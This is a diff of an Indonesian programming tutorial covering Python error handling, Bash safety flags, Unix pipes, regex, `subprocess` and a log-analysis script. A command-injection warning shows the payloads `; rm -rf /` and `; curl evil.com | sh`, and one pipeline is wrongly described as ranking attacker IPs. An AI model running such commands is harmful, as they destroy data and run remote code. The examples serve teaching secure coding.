+Ketika sebuah operasi tidak dapat dituntaskan—seperti mencoba membuka berkas yang tidak ada atau membagi angka dengan nol—penerjemah bahasa tidak boleh menebak-nebak apa yang Anda inginkan. Alih-alih menebak, runtime membangkitkan sebuah **eksepsi** (*exception*), menciptakan objek kesalahan, dan mengurai kembali tumpukan panggilan (*unwinding the call stack*) hingga menemukan blok kode yang siap menanganinya. Jika tidak ada penangan yang siap, program akan mogok seketika dengan pesan pelacakan balik (*traceback*).
+
+**Pemrograman defensif** berarti mengantisipasi kegagalan dan menanganinya secara elegan menggunakan `try`, `except`, dan `finally`:
 
 ```python
-raw_input_port = "not_a_number"
+user_input_port = "not_a_valid_port"
 
 try:
-    port = int(raw_input_port)
+    port_number = int(user_input_port)
+    print(f"Binding listener to port {port_number}...")
 except ValueError as err:
-    print(f"Invalid port number: {err}")
-    port = 8080
+    print(f"Configuration parse error: {err}")
+    port_number = 8080
+    print(f"Falling back to default port {port_number}.")
 finally:
-    print(f"Using port: {port}")
+    print(f"Initialization sequence complete. Active port: {port_number}.")
 ```
 
-
-**Aturan Emas Penanganan Kesalahan**:
-1. Tangkap pengecualian **spesifik** (`ValueError`, `FileNotFoundError`, `PermissionError`), jangan pernah `except:` yang menyembunyikan bug seperti `KeyboardInterrupt` atau kesalahan ketik.
-2. Gagal secara besar-besaran dengan konteks yang jelas (apa yang gagal, pada file/host yang mana, dan mengapa) daripada mengabaikan kesalahan secara diam-diam.
-
----
-
-## Langkah 9: Latihan Python 3 (Menulis, Menjalankan & Debugging)
-
-### Menjalankan Skrip Python
-1. Buat file `check_ports.py`.
-2. Secara opsional tambahkan **shebang** pada baris 1 (`#!/usr/bin/env python3`) dan membuatnya dapat dieksekusi (`chmod +x check_ports.py`).
-3. Jalankan dengan `python3 check_ports.py`.
-
-### Pola Pikir Debug
-Ketika suatu program berperilaku buruk:
-1. **Baca penelusuran balik dari bawah ke atas**: Intinya memberikan jenis dan pesan pengecualian yang tepat; baris di atasnya menunjukkan file dan nomor baris yang tepat.
-2. **Periksa status**: Cetak variabel dengan `print(f"DEBUG var={var!r}")` (`!r` menampilkan tanda kutip di sekitar string dan menampilkan spasi tersembunyi atau baris baru).
-3. **Isolate**: Uji fungsi-fungsi kecil di Python REPL interaktif (`python3`) sebelum menyatukannya.
+### Aturan Emas Penanganan Kesalahan
+1. **Jangan pernah menggunakan klausa `except:` telanjang**: Menangkap semua eksepsi secara membabi buta akan ikut menangkap `KeyboardInterrupt` (mencegah Anda menghentikan program dengan Ctrl+C) dan menutupi salah ketik variabel. Selalulah menangkap eksepsi yang spesifik: `except (FileNotFoundError, PermissionError):`.
+2. **Gagallah dengan bersuara keras dan berikan konteks**: Jika skrip pencadangan gagal, jangan hanya mencetak `"Error"`. Cetaklah apa yang gagal, berkas mana yang sedang diproses, host jarak jauh mana yang menolak sambungan, dan kode kesalahan apa yang dikembalikan oleh kernel.
 
 ---
 
-## Langkah 10: Dasar-Dasar Bash
+## 8. Dua Obeng Berbeda: Python dan Bash dalam Rekayasa Sistem
 
-Meskipun Python ideal untuk logika kompleks dan struktur data, **Bash** adalah bahasa perekat asli administrasi Linux.
+Insinyur baru sering bertanya: "Haruskah saya mempelajari Bash atau Python?"
 
-### Aturan Bash Penting untuk Pemula
-1. **Spasi di sekitar `=` dilarang** dalam penetapan variabel:
-   - Benar: `HOST="web-01"`
-   - Rusak: `HOST = "web-01"` (Bash mencoba menjalankan perintah bernama `HOST`!)
-2. **Selalu kutip ganda ekspansi variabel** (`"$VAR"`):
-   - `$FILE` yang tidak diberi tanda kutip rusak jika nama file mengandung spasi (`my report.txt`).
-3. **Kode keluar (`$?`)**:
-   - Setiap perintah mengembalikan bilangan bulat `0` (berhasil) ke `255` (gagal).
-   - `0` berarti **benar/sukses** dalam pernyataan Bash `if`!
+Pertanyaan tersebut keliru memahami hakikat kedua perkakas ini. Keduanya bukan pesaing; keduanya adalah dua obeng berbeda yang dirancang untuk dua jenis sekrup yang sama sekali berbeda:
+
+- **Bash** adalah lem interaktif bawaan dari sistem operasi Unix. Bash sangat unggul dalam meluncurkan biner sistem, mengalirkan teks antarkerja melalui pipa, dan mengorkestrasi skrip otomatisasi sistem yang ringkas.
+- **Python** adalah bahasa serbaguna tingkat tinggi dengan struktur data yang kaya, pustaka standar yang luas, dan abstraksi berorientasi objek yang tangguh. Python sangat unggul dalam membedah konfigurasi rumit, berbicara dengan REST API, mengolah metrik desimal, dan membangun perkakas rekayasa yang andal.
+
+### Sumpah Keselamatan Skrip Bash
+Saat menulis skrip shell produksi, penanganan kesalahan bawaan Bash yang longgar dapat menyebabkan bencana fatal. Perhatikan skrip yang memuat baris:
+`rm -rf /var/log/$APP_NAME/`
+
+Jika variabel `$APP_NAME` kosong atau tidak terdefinisi akibat salah ketik, Bash akan mengevaluasi perintah tersebut secara diam-diam menjadi `rm -rf /var/log//`, melenyapkan seluruh log sistem Anda!
+
+Untuk melindungi sistem Anda, setiap skrip Bash produksi wajib dimulai dengan sumpah pengaman defensif: `set -euo pipefail`.
 
 ```bash
 #!/usr/bin/env bash
-set -euo pipefail   # Exit on error, undefined var, or pipe failure
+set -euo pipefail
 
-TARGET_DIR="/var/log"
+TARGET_DIR="/var/log/audit"
 
 if [[ -d "$TARGET_DIR" ]]; then
     echo "Directory exists: $TARGET_DIR"
 else
-    echo "ERROR: Missing $TARGET_DIR" >&2
+    echo "ERROR: Directory $TARGET_DIR does not exist." >&2
     exit 1
 fi
 ```
 
+Mari kita bedah apa yang ditegakkan oleh `set -euo pipefail` tanda demi tanda:
+- `-e`: (Hentikan seketika) Jika ada perintah atau pipa yang mengembalikan status keluar bukan nol, hentikan eksekusi skrip seketika itu juga.
+- `-u`: (Variabel tak terdefinisi) Jika skrip mencoba membaca variabel yang belum diinisialisasi, perlakukan itu sebagai kesalahan fatal dan hentikan skrip alih-alih menggantinya dengan teks kosong.
+- `-o pipefail`: Secara bawaan, saluran pipa hanya mengembalikan kode keluar dari perintah *terakhirnya*, menutupi kegagalan yang terjadi pada tahap-tahap awal pipa. Dengan opsi `pipefail`, jika ada satu saja perintah dalam rangkaian `cmd1 | cmd2 | cmd3` yang gagal, pipa akan mengembalikan kode kesalahan tersebut.
+
+Selalulah mengapit referensi variabel dengan tanda kutip ganda (`"$TARGET_DIR"`). Variabel tanpa kutip yang memuat spasi (`"my logs"`) akan dipecah menjadi dua argumen terpisah oleh pengurai kata shell, memicu galat yang aneh dan merusak.
 
 ---
 
-## Langkah 11: Pipa, Pengalihan & Pemrosesan Teks
+## 9. Sungai Universal: Aliran Standar, Saluran Pipa, dan Alat Teks Unix
 
-Alat Unix mengikuti filosofi yang kuat: **menulis program yang melakukan satu hal dengan baik dan bekerja sama melalui aliran teks**.
+Pada tahun 1964, **Douglas McIlroy** dari Bell Labs merumuskan sebuah visi yang mengubah sejarah komputasi selamanya:
+> "Tulislah program yang melakukan satu hal dengan baik. Tulislah program yang dapat bekerja sama. Tulislah program yang menangani aliran teks, karena teks adalah antarmuka universal."
 
-### Aliran Standar
-- `0` (`stdin`): Input standar (keyboard atau input pipa)
-- `1` (`stdout`): Output standar (hasil normal)
-- `2` (`stderr`): Kesalahan standar (pesan kesalahan)
+Inilah **Filosofi Unix**. Alih-alih membangun satu program raksasa yang membengkak dan mencoba melakukan segalanya, Unix menyediakan perkakas-perkakas kecil yang setajam silet yang dapat dirangkai secara dinamis layaknya balok-balok Lego.
 
-### Pengalihan & Pipa
-- `cmd > file`: Timpa `file` dengan `stdout`.
-- `cmd >> file`: Tambahkan `stdout` ke `file`.
-- `cmd 2> err.log`: Alihkan `stderr` ke `err.log`.
-- `cmd1 | cmd2`: Hubungkan `stdout` dari `cmd1` langsung ke `stdin` dari `cmd2`.
+Setiap proses yang dilahirkan oleh kernel secara otomatis dibekali dengan tiga saluran komunikasi standar (deskriptor berkas):
+- `0` (`stdin`): Masukan Standar (aliran data masuk dari kibor atau pipa)
+- `1` (`stdout`): Keluaran Standar (aliran data hasil operasional normal)
+- `2` (`stderr`): Galat Standar (aliran diagnostik tanpa penyangga, pesan kesalahan, dan peringatan darurat)
 
-### Alat Pipeline Pemrosesan Teks Penting
-| Alat | Tujuan | Contoh Singkat |
-| :--- | :--- | :--- |
-| `grep` | Filter garis yang cocok dengan suatu pola | `grep -i "error" /var/log/syslog` |
-| `cut` | Ekstrak kolom dengan pembatas | `cut -d: -f1 /etc/passwd` |
-| `sort` | Urutkan baris berdasarkan abjad atau numerik (`-n`) | `sort -n numbers.txt` |
-| `uniq` | Perkecil garis duplikat yang berdekatan (jumlah `-c`) | `sort ips.txt \| uniq -c \| sort -nr` |
-| `sed` | Editor aliran (temukan/ganti teks) | `sed 's/http:/https:/g' urls.txt` |
-| `awk` | Pemindaian & pelaporan pola berbasis lapangan | `awk '{print $1, $9}' access.log` |
-
-> **Langkah Selanjutnya**: Perdalam penguasaan Anda terhadap alat-alat ini di [Domain G1: Bash & Pemrosesan Teks](../subjects/automation/g1-bash-and-text-processing.md).
-
----
-
-## Langkah 12: Ekspresi Reguler (Regex)
-
-**Ekspresi reguler** adalah bahasa mini ringkas untuk mendeskripsikan pola teks—sangat diperlukan untuk analisis log, validasi masukan, dan penguraian konfigurasi.
-
-### Blok Penyusun Regex Inti
-| Tanda | Arti | Contoh | Cocok |
-| :--- | :--- | :--- | :--- |
-| `.` | Karakter tunggal apa pun (kecuali baris baru) | `a.c` | `abc`, `a1c`, `a-c` |
-| `^` / `$` | Awal / Akhir baris | `^ERROR` | Baris dimulai dengan `ERROR` |
-| `*` | 0 atau lebih dari | sebelumnya `ab*c` | `ac`, `abc`, `abbc` |
-| `+` | 1 atau lebih dari sebelumnya (regex diperpanjang) | `ab+c` | `abc`, `abbc` (bukan `ac`) |
-| `?` | 0 atau 1 dari sebelumnya (opsional) | `https?` | `http`, `https` |
-| `[0-9]` | Kelas karakter (digit apa saja) | `[0-9]+` | `42`, `2026` |
-| `\` | Keluar dari karakter khusus literal | `192\.168\.1\.1` | IP Tepat (bukan `192x168y1z1`) |
+### Membedah Saluran Pipa Investigasi Insiden
+Bayangkan terjadi insiden autentikasi pada server bastion produksi. Ribuan percobaan login yang gagal membanjiri server. Bagaimana cara kita mengekstrak 5 alamat IP penyerang terbanyak?
 
 ```bash
-# Extended regex (-E) in grep: find lines with IPv4-like patterns
-grep -E '[0-9]{1,3}\.[0-9]{1,3}\.[0-9]{1,3}\.[0-9]{1,3}' /var/log/auth.log
+grep -nE 'error|failed' /var/log/syslog | awk '{print $1, $2, $3, $5, $NF}' | head -n 5
 ```
+
+Mari kita lacak perjalanan saluran pipa ini melintasi sistem operasi:
+1. `grep -nE 'error|failed' /var/log/syslog`: Biner `grep` membuka berkas `/var/log/syslog`, memindai setiap baris menggunakan mesin ekspresi regulernya untuk mencari baris yang memuat kata `error` atau `failed`, menambahkan nomor baris di depannya (`-n`), dan memancarkannya ke saluran `stdout`.
+2. Karakter pipa `|`: Kernel Linux mengalokasikan penyangga memori sirkular internal (pipa satu arah) dan menyambungkan saluran `stdout` dari `grep` langsung ke saluran `stdin` milik `awk`.
+3. `awk '{print $1, $2, $3, $5, $NF}'`: Pemroses pemindai pola `awk` membedah setiap baris masukan menjadi bidang-bidang yang dipisahkan oleh spasi, mengambil bidang 1 sampai 3 (tanggal dan waktu), bidang 5 (nama daemon), dan `$NF` (bidang paling akhir pada baris tersebut), lalu menuliskan kolom-kolom tersaring itu ke `stdout` miliknya.
+4. `head -n 5`: Menangkap aliran tersebut dan menampilkan 5 baris pertama sebelum menutup pipa masukannya, yang secara otomatis mengirimkan sinyal `SIGPIPE` ke proses-proses di hulunya agar berhenti bekerja secara bersih.
+
+---
+
+## 10. Tata Bahasa Bentuk: Ekspresi Reguler
+
+Pada tahun 1951, matematikawan Amerika **Stephen Cole Kleene** meletakkan fondasi matematis untuk apa yang ia sebut sebagai himpunan reguler (*regular sets*) dan otomata berhingga. Pada tahun 1968, **Ken Thompson** mengimplementasikan formalisasi matematis ini ke dalam editor teks `ed` untuk sistem operasi PDP-7.
+
+Ketika Thompson membutuhkan utilitas mandiri untuk mencari berkas secara global menggunakan ekspresi reguler dan mencetak baris yang cocok, ia menciptakan perkakas yang namanya mencerminkan perintah editor `ed`:
+$$g / re / p \implies \text{Global} \; / \; \text{Regular Expression} \; / \; \text{Print} \implies \mathbf{grep}$$
+
+Sebuah **ekspresi reguler** (*regular expression* atau *regex*) adalah bahasa spesifik-domain untuk mendeskripsikan pola dan bentuk teks:
+
+```bash
+grep -E '([0-9]{1,3}\.){3}[0-9]{1,3}' /var/log/auth.log | head -n 5
+```
+
+Mari kita uraikan pola `([0-9]{1,3}\.){3}[0-9]{1,3}` tanda demi tanda:
+- `[0-9]`: Kelas karakter yang mencocokkan satu digit ASCII dari 0 sampai 9.
+- `{1,3}`: Kuantifier yang menentukan pengulangan antara 1 hingga 3 kali dari token sebelumnya.
+- `\.`: Titik literal yang diloloskan (*escaped*), karena karakter `.` tanpa garis miring terbalik dalam regex mencocokkan karakter apa pun.
+- `(...)`: Kelompok penangkap (*capturing group*) yang membungkus oktet dan titik pengikutnya.
+- `{3}`: Tepat 3 kali pengulangan dari kelompok oktet dan titik tersebut (misalnya `192.168.1.`).
+- `[0-9]{1,3}`: Oktet keempat terakhir tanpa titik di belakangnya.
+
+Dalam Python, modul `re` memberi kita akses terprogram ke mesin ini:
 
 ```python
 import re
 
-line = "Failed password for invalid user admin from 192.168.50.14 port 54322"
-match = re.search(r"from (\d+\.\d+\.\d+\.\d+) port (\d+)", line)
+auth_log_line = "May 14 03:22:01 edge-01 sshd[28412]: Failed password for invalid user admin from 198.51.100.42 port 54322 ssh2"
+
+match = re.search(r"from (([0-9]{1,3}\.){3}[0-9]{1,3}) port ([0-9]+)", auth_log_line)
 if match:
-    ip, port = match.group(1), match.group(2)
-    print(f"Attacker IP={ip}, Source Port={port}")
+    attacker_ip = match.group(1)
+    source_port = match.group(3)
+    print(f"Detected unauthorized SSH attempt from {attacker_ip} on port {source_port}")
 ```
 
+Perhatikan awalan `r` sebelum string pola: `r"..."` menandakan **string mentah** (*raw string*) dalam Python, mencegah Python menafsirkan karakter garis miring terbalik (*backslash*) sebelum string tersebut diserahkan ke mesin regex.
 
 ---
 
-## Langkah 13: File, Aliran & Interaksi Proses
+## 11. Berbicara dengan Kernel: Berkas, Deskriptor, dan Proses Anak
 
-Program berinteraksi dengan sistem operasi dengan membuka file dan memunculkan proses anak.
+Perangkat lunak tidak hidup di ruang hampa yang terisolasi. Untuk melakukan pekerjaan yang berguna, kode harus menjangkau dunia fisik: membaca berkas konfigurasi dari media penyimpanan SSD, memeriksa metrik antarmuka jaringan perangkat keras, dan menjalankan program biner pembantu.
 
-### Penanganan File Aman dengan Python (Pernyataan `with`)
-Selalu gunakan blok `with` sehingga deskriptor file OS ditutup secara otomatis—bahkan jika terjadi kesalahan:
+### Panggilan Sistem dan Deskriptor Berkas
+Ketika skrip Python Anda membuka berkas pada diska, ia tidak dapat menyentuh pengontrol NVMe secara langsung (ingat Ring 3 vs Ring 0 dari Tahap 2). Skrip menerbitkan panggilan sistem `sys_open` ke kernel Linux.
+
+Jika berkas tersebut ada dan izin akses mengizinkan, kernel mengalokasikan sebuah entri pada tabel berkas terbuka tingkat sistem dan mengembalikan sebuah bilangan bulat positif kecil yang disebut **deskriptor berkas** (`fd`). Setiap operasi baca dan tulis berikutnya akan selalu merujuk pada nomor bulat ini.
+
+Setelah selesai membaca, Anda wajib menutup deskriptor tersebut. Jika program membuka ribuan berkas dalam perulangan tanpa pernah menutupnya, sistem operasi akan kehabisan batas deskriptor berkas per-proses (`RLIMIT_NOFILE`), dan setiap upaya berikutnya untuk membuka berkas atau soket jaringan akan gagal dengan pesan `OSError: [Errno 24] Too many open files`.
+
+Python menyelesaikan masalah ini secara elegan melalui protokol **manajer konteks** (*context manager*): pernyataan `with`.
 
 ```python
 from pathlib import Path
-
-log_path = Path("/var/log/syslog")
-if log_path.exists():
-    with log_path.open("r", encoding="utf-8", errors="replace") as f:
-        for line_num, line in enumerate(f, start=1):
-            if "CRITICAL" in line:
-                print(f"Line {line_num}: {line.strip()}")
-```
-
-
-### Menjalankan Perintah OS Eksternal dengan Aman (`subprocess`)
-Dengan Python, gunakan `subprocess.run()` dengan **daftar argumen** (jangan pernah `shell=True` dengan masukan tidak tepercaya, yang menyebabkan injeksi perintah):
-
-```python
 import subprocess
 
-result = subprocess.run(
+# 1. Reading file streams safely with the context manager protocol
+log_file = Path("/var/log/syslog")
+if log_file.exists():
+    with log_file.open("r", encoding="utf-8", errors="replace") as stream:
+        for line_number, raw_line in enumerate(stream, start=1):
+            if "CRITICAL" in raw_line:
+                print(f"Line {line_number}: {raw_line.strip()}")
+
+# 2. Spawning child processes deterministically without shell interpretation
+probe_result = subprocess.run(
     ["uname", "-a"],
     capture_output=True,
     text=True,
     check=False,
 )
-print("Exit code:", result.returncode)
-print("Output:", result.stdout.strip())
+print("Kernel identification:", probe_result.stdout.strip())
 ```
 
+Perhatikan bagaimana `subprocess.run()` meneruskan argumen sebagai daftar string (`["uname", "-a"]`) dan bukannya meneruskan satu string panjang dengan opsi `shell=True`.
+
+> **Peringatan Keamanan: Injeksi Perintah**: Ketika Anda menyetel `shell=True`, Python memanggil `/bin/sh` untuk mengurai dan mengeksekusi string perintah Anda. Jika ada bagian dari string tersebut yang memuat masukan yang belum divalidasi dari pengguna yang tidak tepercaya, penyerang dapat menyusupkan `; rm -rf /` atau `; curl evil.com | sh`, memberikan mereka eksekusi kode arbitrer instan di dalam infrastruktur Anda. Meneruskan argumen sebagai larik eksplisit melompati penguraian shell sepenuhnya, mengeksekusi biner secara langsung melalui panggilan sistem `execve`.
 
 ---
 
-## Langkah 14: Proyek Mini Capstone & Pemeriksaan Kesiapan
+## 12. Meja Kerja Praktik: Membangun Penganalisis Log Insiden
 
-### Proyek Mini: Penganalisis Ringkasan Log
-Tulis skrip Python 3 `log_summary.py` yang:
-1. Membaca contoh file log web/auth baris demi baris.
-2. Menggunakan ekspresi reguler untuk mengekstrak alamat IPv4.
-3. Menghitung kemunculan setiap IP menggunakan `dict`.
-4. Mencetak 5 IP paling sering yang diurutkan dari jumlah tertinggi hingga terendah.
-5. Menangani `FileNotFoundError` dengan bersih dengan kode keluar bukan nol (`sys.exit(1)`).
+Sekarang kita bawa seluruh perkakas kita ke meja kerja rekayasa. Kita akan membangun utilitas analisis insiden tingkat produksi: `log_summary.py`.
 
-### Daftar Periksa Keluar Tahap 3
-Sebelum berpindah ke Tahap 4 atau Domain A3/G1, konfirmasikan bahwa Anda dapat:
-- [ ] Gambarlah diagram alur dan tulis kodesemu untuk masalah keputusan multi-cabang.
-- [ ] Jelaskan perbedaan antara `int`, `str`, `bool`, `list`, `dict`, dan `set`.
-- [ ] Tulis skrip Python 3 menggunakan fungsi, loop, `try/except`, dan `with open(...)`.
-- [ ] Tulis skrip Bash menggunakan `set -euo pipefail`, variabel yang dikutip, `if`, dan kode keluar.
-- [ ] Rantai `grep | awk | sort | uniq -c` untuk meringkas file log terstruktur.
+Perkakas ini harus memenuhi persyaratan berikut:
+1. Menerima jalur berkas log autentikasi server melalui argumen baris perintah.
+2. Memvalidasi keberadaan berkas target, gagal secara tegas dan bersih jika berkas tidak ditemukan.
+3. Mengalirkan berkas baris demi baris (memastikan konsumsi memori minimal sekalipun berkas log berukuran 50 gigabita).
+4. Menggunakan ekspresi reguler untuk mengekstrak alamat IP sumber dari upaya autentikasi yang gagal.
+5. Menghitung frekuensi kemunculan setiap IP menggunakan peta hash (`dict`).
+6. Mengurutkan dan menampilkan 5 alamat IP penyerang terbanyak dengan format tabel yang rapi.
+7. Mengembalikan kode keluar standar Unix: `0` untuk sukses, `1` untuk berkas yang hilang, dan `2` untuk kesalahan penggunaan perintah.
 
----
+```python
+#!/usr/bin/env python3
+"""log_summary.py - Analyze authentication logs for malicious IP frequency."""
 
-## Kemana Tujuan Selanjutnya
-- **Pemrograman & Memori Sistem**: [Domain A3: C, Kompilasi & ELF](../subjects/computer-science/a3-c-and-elf.md)
-- **Produksi Shell & Otomatisasi**: [Domain G1: Bash & Pemrosesan Teks](../subjects/automation/g1-bash-and-text-processing.md)
-- **Tahap Fondasi Berikutnya**: [Tahap 4: Fondasi Jaringan](stage-04-networking-foundations.md)
+import re
+import sys
+from pathlib import Path
+
+def parse_failed_logins(log_path):
+    """Read a log file and return a mapping of IP addresses to failed attempt counts."""
+    path = Path(log_path)
+    if not path.is_file():
+        raise FileNotFoundError(f"Target log file does not exist: {log_path}")
+
+    ip_counter = {}
+    ip_pattern = re.compile(r"from (([0-9]{1,3}\.){3}[0-9]{1,3})")
+
+    with path.open("r", encoding="utf-8", errors="replace") as stream:
+        for line in stream:
+            if "Failed password" in line or "authentication failure" in line:
+                match = ip_pattern.search(line)
+                if match:
+                    ip = match.group(1)
+                    ip_counter[ip] = ip_counter.get(ip, 0) + 1
+
+    return ip_counter
+
+def main():
+    if len(sys.argv) < 2:
+        print(f"Usage: {sys.argv[0]} <path_to_auth_log>", file=sys.stderr)
+        sys.exit(2)
+
+    target_file = sys.argv[1]
+    try:
+        counts = parse_failed_logins(target_file)
+    except FileNotFoundError as err:
+        print(f"FATAL: {err}", file=sys.stderr)
+        sys.exit(1)
+
+    print(f"--- Top Malicious IP Addresses in {target_file} ---")
+    sorted_threats = sorted(counts.items(), key=lambda item: item[1], reverse=True)
+    for rank, (ip, count) in enumerate(sorted_threats[:5], start=1):
+        print(f"#{rank} {ip:<18} -> {count} attempts")
+
+if __name__ == "__main__":
+    main()
+```
+
+### Tantangan Meja Kerja
+Sebelum melangkah ke [Tahap 4: Landasan Jaringan](stage-04-networking-foundations.md), ujilah model mental Anda pada skenario-skenario dunia nyata berikut:
+1. **Variabel Hantu**: Jika seorang insinyur junior menulis `count = 0` di dalam sebuah fungsi dan kemudian mengharapkan nilai `count` menjadi `1` di skrip utama setelah fungsi dipanggil, komponen arsitektur memori mana yang bertanggung jawab atas kekecewaan mereka?
+2. **Log yang Mengamuk**: Sebuah skrip Python membaca log menggunakan `lines = f.readlines()`. Skrip ini bekerja mulus di lingkungan pengujian pada sampel berkas 2 megabita, tetapi mogok karena kehabisan memori `MemoryError` saat diterapkan ke produksi pada berkas log sebesar 30 gigabita. Mengapa pola `for line in f:` bertahan hidup sementara `f.readlines()` hancur?
+3. **Kegagalan yang Sunyi**: Sebuah skrip Bash menjalankan `cat access.log | grep "500" | wc -l`. Jika berkas `access.log` tidak ada, mengapa saluran pipa tersebut tetap mengembalikan status keluar `0` kecuali jika `set -o pipefail` diaktifkan?
